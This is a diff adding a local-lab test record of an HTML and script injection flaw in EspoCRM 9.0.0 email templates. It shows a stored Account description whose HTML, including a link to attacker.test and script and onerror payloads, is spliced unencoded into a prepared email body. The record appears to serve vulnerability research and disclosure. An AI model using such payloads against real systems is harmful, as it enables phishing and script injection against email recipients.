@@ -1,0 +1,9 @@
+L6/L10 - EmailTemplate prepare: record field value substituted into email HTML (input to the MailHog send test)
+Local test lab only. Captured 2026-12-01 17:00 UTC. EspoCRM 9.0.0 (commit edc39c2), http://localhost:8080.
+Account.name is pattern-validated and REJECTS HTML (POST with HTML name -> 400 validationFailure/pattern).
+Account.description (text field) has no such pattern; it stores HTML verbatim. Account id: 6b0efcf92949d8c47.
+Template body: <p>About: {Account.description} - end.</p> (isHtml=true)
+POST /api/v1/EmailTemplate/:id/prepare  {parentType:Account,parentId:6b0efcf92949d8c47} -> prepared body (verbatim):
+<p>About: <a href="//attacker.test">INJ6L10</a> <script>alert(1)</script> <img src=x onerror=alert(2)> — end.</p>
+
+Result: EmailTemplate Formatter does NOT HTML-encode the field value (Formatter.php:120/176); the <a href>, <script> and <img onerror> are spliced raw into the HTML body (Processor.php:287).
